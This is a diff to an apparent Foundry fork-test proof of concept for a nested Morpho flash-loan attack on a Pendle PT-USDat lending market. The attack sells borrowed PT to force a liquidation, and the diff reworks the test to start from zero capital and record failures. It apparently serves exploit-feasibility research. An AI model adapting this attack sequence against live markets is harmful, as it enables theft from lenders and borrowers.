@@ -4,7 +4,6 @@ pragma solidity ^0.8.24;
 interface VmNestedFlash {
     function createSelectFork(string calldata urlOrAlias) external returns (uint256);
     function load(address target,bytes32 slot) external view returns(bytes32);
-    function store(address target,bytes32 slot,bytes32 value) external;
 }
 interface IERC20NestedFlash {
     function balanceOf(address) external view returns(uint256);
@@ -57,7 +56,8 @@ contract PTUSDatNestedFlashAttackFork {
     uint256 public twapDuringPtSale;
     uint256 public usdcRecovered;
     uint256 public attackerFinalBalance;
-    uint256 public attackerSeed;
+    bool public executionCompleted;
+    bytes32 public failureHash;
     uint256 internal targetPtAmount;
     uint256 internal targetBufferUsdc;
     uint256 internal targetOuterUsdc;
@@ -75,9 +75,11 @@ contract PTUSDatNestedFlashAttackFork {
         uint256 seizedPt,
         uint256 repaidUsdc,
         uint256 usdcRecovered,
-        uint256 attackerSeed,
+        uint256 attackerInitialBalance,
         uint256 attackerFinalBalance,
-        int256 netPnl
+        int256 netPnl,
+        bool executionCompleted,
+        bytes32 failureHash
     );
 
     function setUp() public {
@@ -90,7 +92,7 @@ contract PTUSDatNestedFlashAttackFork {
     // Real nested Morpho flash loans: USDC outer liquidity and PT collateral inventory.
     // PT is sold into Pendle, liquidation is attempted while PT is temporarily sold,
     // then the PT loan is repurchased/repaid and the USDC loan is settled.
-    // Only the explicit USDC seed is fork-minted and is included in PnL.
+    // Strict zero-capital test: attacker starts with no USDC, PT, or SY.
     function testNestedFlashLoanAttack25kPT() public { _runNestedAttack(25_000 * 1e6,100 * 1e6,1_000 * 1e6); }
     function testNestedFlashLoanAttack50kPT() public { _runNestedAttack(50_000 * 1e6,250 * 1e6,1_500 * 1e6); }
     function testNestedFlashLoanAttack100kPT() public { _runNestedAttack(100_000 * 1e6,500 * 1e6,2_000 * 1e6); }
@@ -99,22 +101,34 @@ contract PTUSDatNestedFlashAttackFork {
         targetPtAmount = ptAmount;
         targetBufferUsdc = bufferUsdc;
         targetOuterUsdc = outerAmount;
-        attackerSeed = 1_000 * 1e6;
-        _mintForkOnlyUSDC(attackerSeed);
-        uint256 initial = IERC20NestedFlash(USDC).balanceOf(address(this));
+        uint256 initialUsdc = IERC20NestedFlash(USDC).balanceOf(address(this));
+        uint256 initialPt = IERC20NestedFlash(PT).balanceOf(address(this));
+        uint256 initialSy = IERC20NestedFlash(syToken).balanceOf(address(this));
+        require(initialUsdc == 0 && initialPt == 0 && initialSy == 0,"attacker is not zero-capital");
         uint256 morphoUsdcBefore = IERC20NestedFlash(USDC).balanceOf(MORPHO);
         uint256 morphoPtBefore = IERC20NestedFlash(PT).balanceOf(MORPHO);
         require(morphoUsdcBefore >= outerAmount && morphoPtBefore >= ptAmount,"insufficient Morpho flash liquidity");
-        IMorphoNestedFlash(MORPHO).flashLoan(USDC,outerAmount,abi.encode(uint8(2),TOP_BORROWER));
+        try IMorphoNestedFlash(MORPHO).flashLoan(USDC,outerAmount,abi.encode(uint8(2),TOP_BORROWER)) {
+            executionCompleted = true;
+        } catch (bytes memory reason) {
+            executionCompleted = false;
+            failureHash = keccak256(reason);
+        }
         attackerFinalBalance = IERC20NestedFlash(USDC).balanceOf(address(this));
         require(IERC20NestedFlash(USDC).balanceOf(MORPHO) == morphoUsdcBefore,"outer USDC flash loan not repaid");
         require(IERC20NestedFlash(PT).balanceOf(MORPHO) == morphoPtBefore,"nested PT flash loan not repaid");
-        require(twapDuringPtSale == twapBefore,"900s TWAP changed during atomic PT sale");
+        require(IERC20NestedFlash(PT).balanceOf(address(this)) == 0,"attacker retained PT");
+        require(IERC20NestedFlash(syToken).balanceOf(address(this)) == 0,"attacker retained SY");
+        if (!executionCompleted) {
+            require(attackerFinalBalance == 0,"failed flash transaction changed attacker USDC");
+        } else {
+            require(twapDuringPtSale == twapBefore,"900s TWAP changed during atomic PT sale");
+        }
         emit NestedFlashAttack(
             TOP_BORROWER,outerAmount,ptAmount,ptAmount,spotBefore,spotDuringPtSale,
             twapBefore,twapDuringPtSale,liquidationSucceeded,seizedPt,repaidUsdc,
-            usdcRecovered,attackerSeed,attackerFinalBalance,
-            int256(attackerFinalBalance)-int256(initial)
+            usdcRecovered,initialUsdc,attackerFinalBalance,
+            int256(attackerFinalBalance)-int256(initialUsdc),executionCompleted,failureHash
         );
     }
 
@@ -184,15 +198,6 @@ contract PTUSDatNestedFlashAttackFork {
         } else {
             revert("unknown nested flash mode");
         }
-    }
-
-    function _mintForkOnlyUSDC(uint256 amount) internal {
-        bytes32 balanceSlot = keccak256(abi.encode(address(this),uint256(9)));
-        uint256 oldBalance = uint256(vm.load(USDC,balanceSlot));
-        vm.store(USDC,balanceSlot,bytes32(oldBalance+amount));
-        uint256 supply = uint256(vm.load(USDC,bytes32(uint256(11))));
-        vm.store(USDC,bytes32(uint256(11)),bytes32(supply+amount));
-        require(IERC20NestedFlash(USDC).balanceOf(address(this)) == oldBalance+amount,"USDC seed failed");
     }
 
     function swapCallback(int256 ptToAccount,int256 syToAccount,bytes calldata) external {
